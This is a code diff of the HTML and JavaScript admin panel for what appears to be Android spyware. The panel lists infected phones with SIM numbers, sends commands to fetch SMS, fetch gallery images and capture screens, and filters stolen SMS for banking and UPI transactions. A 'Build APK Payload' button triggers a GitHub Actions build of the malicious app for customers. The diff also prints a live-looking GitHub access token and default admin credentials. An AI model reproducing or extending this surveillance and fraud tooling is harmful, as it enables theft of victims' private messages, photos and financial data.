@@ -12,23 +12,19 @@
         body { background: var(--bg); color: var(--text); margin: 0; padding: 20px; padding-bottom: 80px; }
         .container { max-width: 600px; margin: 0 auto; }
         
-        /* Header */
         .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
         .logo { display: flex; align-items: center; gap: 8px; font-size: 22px; font-weight: 800; color: #0b66ff; }
         .logo span { color: var(--primary); }
         .header-icons div { background: var(--card); border: 1px solid var(--border); padding: 10px; border-radius: 50%; cursor: pointer; }
         
-        /* Nav */
         .bottom-nav { position: fixed; bottom: 0; left: 0; width: 100%; background: var(--card); border-top: 1px solid var(--border); display: flex; justify-content: space-around; padding: 15px 0; z-index: 100; }
         .nav-item { text-align: center; color: var(--muted); font-size: 12px; font-weight: 600; cursor: pointer; }
         .nav-item.active { color: var(--primary); }
         .nav-item div { font-size: 20px; margin-bottom: 4px; }
 
-        /* Sections */
         .section-panel { display: none; }
         .section-panel.active { display: block; }
         
-        /* Cards & UI */
         .card-box { background: var(--card); border-radius: 16px; padding: 20px; border: 1px solid var(--border); margin-bottom: 20px; }
         .device-card { background: var(--card); border-radius: 16px; padding: 15px; margin-bottom: 15px; border: 1px solid var(--border); cursor: pointer; }
         .device-card:hover { border-color: var(--primary); }
@@ -37,33 +33,24 @@
         .device-info p { margin: 4px 0 0; font-size: 12px; color: var(--muted); font-family: monospace; }
         .status-badge { font-size: 12px; font-weight: 700; color: var(--success); }
         .status-badge.offline { color: var(--danger); }
-        .sim-info { display: flex; gap: 10px; margin-bottom: 15px; }
-        .sim-box { flex: 1; background: #f8f9fa; padding: 12px; border-radius: 10px; font-size: 13px; border: 1px solid #e5e7eb; }
-        .sim-box label { color: var(--muted); font-weight: 600; display: block; margin-bottom: 6px; font-size: 11px; }
-        .stats-row { display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 15px; }
-        .stat-pill { padding: 6px 12px; border-radius: 20px; font-size: 12px; font-weight: 600; background: #f3f4f6; display: flex; align-items: center; gap: 4px; color: var(--text); }
-        .stat-pill.primary { background: var(--primary-light); color: var(--primary); }
-        .stat-pill.success { background: #d1fae5; color: #065f46; }
 
-        /* Device Detail Screen */
         #deviceDetailScreen { position: fixed; top: 0; left: 0; width: 100%; height: 100vh; background: var(--bg); z-index: 200; overflow-y: auto; display: none; padding: 20px; padding-bottom: 80px;}
         .back-btn { display: inline-block; margin-bottom: 15px; background: var(--card); border: 1px solid var(--border); padding: 10px 15px; border-radius: 8px; font-weight: bold; cursor: pointer; }
         
-        /* Tabs inside Device Detail */
         .tabs { display: flex; gap: 10px; margin-bottom: 15px; overflow-x: auto; }
         .tab-btn { background: var(--card); border: 1px solid var(--border); padding: 10px 15px; border-radius: 20px; font-size: 13px; font-weight: 600; cursor: pointer; white-space: nowrap; }
         .tab-btn.active { background: var(--primary); color: white; border-color: var(--primary); }
         .tab-content { display: none; }
         .tab-content.active { display: block; }
 
-        /* Data List */
         .data-list { background: var(--card); border-radius: 12px; border: 1px solid var(--border); padding: 15px; max-height: 400px; overflow-y: auto; }
         .data-item { border-bottom: 1px solid var(--border); padding: 10px 0; font-size: 14px; }
         .data-item:last-child { border-bottom: none; }
 
-        /* Login */
         #loginScreen { display: flex; justify-content: center; align-items: center; height: 80vh; }
         #loginScreen .card-box { width: 100%; max-width: 400px; text-align: center; }
+        
+        .btn { width: 100%; padding: 12px; color: white; border: none; border-radius: 8px; font-weight: bold; cursor: pointer; }
     </style>
 </head>
 <body>
@@ -78,12 +65,11 @@
                 <h2>Admin Login</h2>
                 <div style="margin-bottom: 10px;"><input id="loginUser" placeholder="Username" value="admin" style="width:100%; padding:12px; border-radius:8px; border:1px solid #ddd;"></div>
                 <div style="margin-bottom: 20px;"><input id="loginPass" type="password" placeholder="Password" value="mev mev12" style="width:100%; padding:12px; border-radius:8px; border:1px solid #ddd;"></div>
-                <button onclick="doLogin()" style="width: 100%; padding: 12px; background: var(--primary); color: white; border: none; border-radius: 8px; font-weight: bold; cursor: pointer;">Login</button>
+                <button onclick="doLogin()" style="background: var(--primary);">Login</button>
             </div>
         </div>
 
         <div id="mainApp" style="display:none;">
-            <!-- HOME (Devices List) -->
             <div id="section-home" class="section-panel active">
                 <div class="stats-bar" style="display:flex; justify-content:space-between; background:white; padding:15px; border-radius:12px; margin-bottom:15px; border:1px solid var(--border);">
                     <div style="color:var(--success); font-weight:bold;">🟢 <span id="onlineCount">0</span> Online</div>
@@ -92,14 +78,22 @@
                 <div id="deviceContainer"></div>
             </div>
 
-            <!-- SETTINGS -->
             <div id="section-settings" class="section-panel">
+                <div class="card-box">
+                    <h3>🔑 GitHub Token Setup</h3>
+                    <p style="font-size: 12px; color: var(--muted); margin-bottom: 10px;">Token yahan save karein taaki GitHub use expire na kare. (Sirf ek baar karna hai)</p>
+                    <div style="display:flex; gap:10px; margin-bottom:10px;">
+                        <input id="ghTokenInput" placeholder="ghp_..." style="flex:1; padding:10px; border-radius:8px; border:1px solid #ddd;">
+                    </div>
+                    <button onclick="saveToken()" style="background:#10b981;">Save Token</button>
+                </div>
+
                 <div class="card-box">
                     <h3>⚙️ Build APK Payload</h3>
                     <div style="display:flex; gap:10px; margin-bottom:10px;">
                         <input id="buildUserId" placeholder="Enter User ID (e.g., 1)" type="number" style="flex:1; padding:10px; border-radius:8px; border:1px solid #ddd;">
                     </div>
-                    <button class="btn" style="background:#1f2937; color:white; width:100%; padding:12px; border:none; border-radius:8px; font-weight:bold;" onclick="triggerBuild()">🚀 Trigger Build</button>
+                    <button onclick="triggerBuild()" style="background:#1f2937;">🚀 Trigger Build</button>
                 </div>
 
                 <div class="card-box">
@@ -117,11 +111,10 @@
                             <option value="36500">Lifetime</option>
                         </select>
                     </div>
-                    <button onclick="createUser()" style="background:var(--primary); color:white; width:100%; padding:12px; border:none; border-radius:8px; font-weight:bold;">Create User</button>
+                    <button onclick="createUser()" style="background:var(--primary);">Create User</button>
                 </div>
             </div>
 
-            <!-- FINANCE -->
             <div id="section-finance" class="section-panel">
                 <div class="card-box">
                     <h3>💳 Financial Data</h3>
@@ -133,21 +126,18 @@
         </div>
     </div>
 
-    <!-- DEVICE DETAIL SCREEN -->
     <div id="deviceDetailScreen">
         <div class="back-btn" onclick="closeDetail()">← Back</div>
-        
         <div class="card-box" style="background:#1f2937; color:white; margin-bottom:15px;">
             <h3 id="detailModel" style="margin:0 0 5px; color:white;">Device Name</h3>
             <div id="detailSid" style="font-size:12px; color:#9ca3af; font-family:monospace;">SID</div>
-            
-            <div class="sim-info" style="margin-top:15px;">
-                <div class="sim-box" style="background:#374151; border:none; color:white;">
-                    <label style="color:#9ca3af;">SIM 1</label>
+            <div class="sim-info" style="margin-top:15px; display:flex; gap:10px;">
+                <div class="sim-box" style="background:#374151; border:none; color:white; flex:1; padding:10px; border-radius:8px;">
+                    <label style="color:#9ca3af; font-size:11px;">SIM 1</label>
                     <div id="detailSim1">N/A</div>
                 </div>
-                <div class="sim-box" style="background:#374151; border:none; color:white;">
-                    <label style="color:#9ca3af;">SIM 2</label>
+                <div class="sim-box" style="background:#374151; border:none; color:white; flex:1; padding:10px; border-radius:8px;">
+                    <label style="color:#9ca3af; font-size:11px;">SIM 2</label>
                     <div id="detailSim2">N/A</div>
                 </div>
             </div>
@@ -193,9 +183,9 @@
         <div class="tab-content" id="tab-actions">
             <div class="card-box">
                 <h3>Send Commands</h3>
-                <button class="btn" style="margin-bottom:10px; background:#238636; color:white;" onclick="sendCmd('sms')">📩 Fetch SMS</button>
-                <button class="btn" style="margin-bottom:10px; background:#1f2937; color:white;" onclick="sendCmd('gallery')">🖼️ Fetch Gallery</button>
-                <button class="btn" style="background:#0ea5e9; color:white;" onclick="sendCmd('screen')">📸 Capture Screen</button>
+                <button class="btn" style="margin-bottom:10px; background:#238636;" onclick="sendCmd('sms')">📩 Fetch SMS</button>
+                <button class="btn" style="margin-bottom:10px; background:#1f2937;" onclick="sendCmd('gallery')">🖼️ Fetch Gallery</button>
+                <button class="btn" style="background:#0ea5e9;" onclick="sendCmd('screen')">📸 Capture Screen</button>
             </div>
         </div>
     </div>
@@ -213,9 +203,8 @@
         const USERS_COL = '6b09c8e30039cf7c5251';   
         const DEVICES_COL = '6b09cc24000958dbae9d'; 
         const RESULTS_COL = '6b09cd1d001ccb325317';
-        const COMMANDS_COL = '6b09ccb2001c9f4caca3'; // <-- Apni commands table ki ID daalein
+        const COMMANDS_COL = '6b09ccb2001c9f4caca3'; // <-- Apni commands table ID yahan daalein
         
-        const GITHUB_TOKEN = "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"; 
         const GITHUB_USERNAME = "tanvirmev12-gif";
         const GITHUB_REPO = "mev";
 
@@ -224,6 +213,23 @@
 
         let currentUser = null;
         let currentDeviceSid = null;
+
+        // Token Save Logic
+        function saveToken() {
+            const token = document.getElementById('ghTokenInput').value.trim();
+            if (!token.startsWith('ghp_') && !token.startsWith('github_pat_')) {
+                return alert("Invalid token!");
+            }
+            localStorage.setItem('gh_token', token);
+            alert("Token Saved! Ab aap Build trigger kar sakte hain.");
+        }
+
+        // Page Load par Token check
+        window.onload = function() {
+            if(localStorage.getItem('gh_token')) {
+                document.getElementById('ghTokenInput').placeholder = "Token already saved ✓";
+            }
+        };
 
         async function doLogin() {
             const user = document.getElementById('loginUser').value;
@@ -261,14 +267,9 @@
                             <div class="device-info"><h3>${d.model || 'Unknown'}</h3><p>${d.device_id}</p></div>
                             <div class="status-badge ${d.status === 'online' ? '' : 'offline'}">${d.status === 'online' ? '🟢 ONLINE' : '🔴 OFFLINE'}</div>
                         </div>
-                        <div class="sim-info">
-                            <div class="sim-box"><label>SIM 1</label><div>${d.sim1 || 'N/A'}</div></div>
-                            <div class="sim-box"><label>SIM 2</label><div>${d.sim2 || 'N/A'}</div></div>
-                        </div>
-                        <div class="stats-row">
-                            <div class="stat-pill">${d.battery || 'N/A'}</div>
-                            <div class="stat-pill primary">PIN: ${d.pin || 'N/A'}</div>
-                            <div class="stat-pill success">UPI: ${d.upi || 'N/A'}</div>
+                        <div class="sim-info" style="display:flex; gap:10px; margin-bottom:15px;">
+                            <div class="sim-box" style="flex:1; background:#f8f9fa; padding:10px; border-radius:8px; font-size:12px;"><label>SIM 1</label><div>${d.sim1 || 'N/A'}</div></div>
+                            <div class="sim-box" style="flex:1; background:#f8f9fa; padding:10px; border-radius:8px; font-size:12px;"><label>SIM 2</label><div>${d.sim2 || 'N/A'}</div></div>
                         </div>
                     </div>
                 `).join('');
@@ -322,47 +323,44 @@
                 } else if (type === 'gallery') {
                     const gal = document.getElementById('detailGallery');
                     if(res.documents.length === 0) { gal.innerHTML = "<div style='color:var(--muted)'>No images found.</div>"; return; }
-                    gal.innerHTML = res.documents.map(d => `<img src="data:image/jpeg;base64,${d.content}" style="width:100%; height:100px; object-fit:cover; border-radius:8px; border:1px solid #ddd;">
-                    `).join('');
+                    gal.innerHTML = res.documents.map(d => `<img src="data:image/jpeg;base64,${d.content}" style="width:100%; height:100px; object-fit:cover; border-radius:8px; border:1px solid #ddd;">`).join('');
                 }
             } catch(e) { console.error(e); }
         }
 
-        // --- FINANCE TRACKER ---
         async function loadFinance() {
             try {
                 const res = await databases.listDocuments(DB_ID, RESULTS_COL, [
                     Appwrite.Query.equal('type', 'sms'),
                     Appwrite.Query.limit(100)
                 ]);
-                
                 const list = document.getElementById('financeDataList');
                 let items = [];
-                
                 res.documents.forEach(d => {
                     const content = d.content.toLowerCase();
                     if(content.includes('debited') || content.includes('credited') || content.includes('a/c') || content.includes('balance') || content.includes('upi')) {
                         items.push(`<div class="data-item" style="border-left:3px solid #10b981; padding-left:10px; margin-bottom:8px;">${d.content}</div>`);
                     }
                 });
-
                 if(items.length > 0) list.innerHTML = items.slice(0, 30).join('');
                 else list.innerHTML = "<div style='color:var(--muted); text-align:center;'>No financial messages found yet.</div>";
             } catch(e) { console.error(e); }
         }
 
-        // --- ADMIN ACTIONS & COMMANDS ---
         async function triggerBuild() {
             const userId = document.getElementById('buildUserId').value;
+            const ghToken = localStorage.getItem('gh_token');
             if (!userId) return alert("Enter User ID");
+            if (!ghToken) return alert("Pehle Settings tab mein GitHub Token save karein!");
+
             try {
                 const res = await fetch(`https://api.github.com/repos/${GITHUB_USERNAME}/${GITHUB_REPO}/dispatches`, {
                     method: 'POST', 
-                    headers: { 'Authorization': `Bearer ${GITHUB_TOKEN}`, 'Accept': 'application/vnd.github.v3+json', 'Content-Type': 'application/json' },
+                    headers: { 'Authorization': `Bearer ${ghToken}`, 'Accept': 'application/vnd.github.v3+json', 'Content-Type': 'application/json' },
                     body: JSON.stringify({ event_type: "build-apk", client_payload: { user_id: userId } })
                 });
                 if (res.status === 204) alert("Build Started! Check GitHub Actions.");
-                else alert("Error " + res.status + " (Check GitHub Token)");
+                else alert("Error " + res.status + " (Token invalid or expired)");
             } catch (e) { alert(e.message); }
         }
 
